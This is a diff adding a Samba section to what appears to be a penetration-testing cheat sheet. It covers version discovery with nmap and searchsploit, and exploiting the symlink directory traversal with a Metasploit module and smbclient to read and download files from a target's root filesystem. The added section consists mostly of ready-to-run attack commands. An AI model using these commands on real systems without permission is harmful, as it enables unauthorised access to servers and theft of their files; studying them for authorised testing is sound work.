@@ -56,5 +56,24 @@ Supported hash formats for CrackMapExec:
 + `LMHash:NTHASH`
 + `NTHASH`
 
+# Samba
+## Outdated Samba
+Check for Samba version: `sudo nmap --script smb-os-discovery -p <target>`
+Searchsploit: `searchsploit <samba> <full_version>`
 
+## Samba Symlink Directory Traversal
+Requirements:
++ Writable share
++ Widelinks set to `yes` in the `smb.conf` file
 
+Check for writable share: `smbmap -H <IP>`
+If we have a writable share use: `msfconsole -q -x 'use admin/smb/samba_symlink_traversal; set RHOST <target_IP>;set SMBSHARE <writable_share>;run'`
+
+We should receive a `rootfs` directory from the above command
+
+Run: `smbclient \\\\<IP>\\tmp -N`
+
+Then you can navigate into the rootfs folder and then can run SMB commands from the root directory on the machine.
+SMB Commands:
+`get <file>`: Download file
+`tar <attacker_file_path> *`: Download entire directory into tar file
